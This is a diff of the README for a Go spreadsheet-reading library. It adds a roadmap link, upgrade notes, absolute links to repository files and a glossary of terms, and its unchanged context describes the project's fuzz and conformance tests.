+The full plan is at <https://xlsx-tools-go.faberengineering.tech/roadmap/>.
+
+## Upgrade from an earlier version
+
+Read [CHANGELOG.md](https://github.com/faber-eng/xlsx-tools-go/blob/main/CHANGELOG.md) for the full list of changes. The sections "Changed" tell you what to change in your code.
 
 ## Work on this repository
 
@@ -1233,8 +1602,21 @@ go test -run '^$' -fuzz FuzzFormula -fuzztime 10m
 
 `FuzzTextWorkbook` does the same for the HTML, SpreadsheetML and tab-separated readers. Its seeds are the files in `testdata/read/text/files`. `TestTextWorkbookMutants` runs mutants of the seeds with a fixed seed on each test run. `FuzzFormula` changes the formula text and the formula elements of `.xlsx` and SpreadsheetML files. It checks three things. The tokenizer keeps each text that has no reference. A read with `Formulas` gives the same results as a read without it. All errors are `*ReadError`. `TestFormulaMutants` runs 4,000 mutants on each test run. `TestFormulaConformance` compares the formula values with the npm package for each file in `testdata/formulas/files`.
 
-Read [`AGENTS.md`](AGENTS.md) and [`MEMORY.md`](MEMORY.md) before you change the code.
+Read [`AGENTS.md`](https://github.com/faber-eng/xlsx-tools-go/blob/main/AGENTS.md) and [`MEMORY.md`](https://github.com/faber-eng/xlsx-tools-go/blob/main/MEMORY.md) before you change the code.
+
+## Words in this document
+
+| Word | Meaning |
+|---|---|
+| Stream | Data that moves in parts. The library writes each part and then forgets it. |
+| Escape | Change `<`, `>`, `&` and quotes to codes, so that text cannot change the HTML. |
+| Page | A group of rows that your code reads from the database in one query. |
+| Workbook file | A file that the reader opens: `.xlsx`, `.xls`, an HTML table, a SpreadsheetML 2003 file or tab-separated text. |
+| Peak memory | The peak working set of the process: the largest amount of memory that it holds during an action. |
+| Cell slot | One place in a row, from column A to the last cell of the row. The empty cells before a cell also use slots. |
+| BIFF8 | The binary format of Excel 97-2003 `.xls` files. |
+| SpreadsheetML | The XML format of Excel "XML Spreadsheet 2003" files. |
 
 ## License
 
-MIT
+MIT. See [LICENSE](https://github.com/faber-eng/xlsx-tools-go/blob/main/LICENSE).
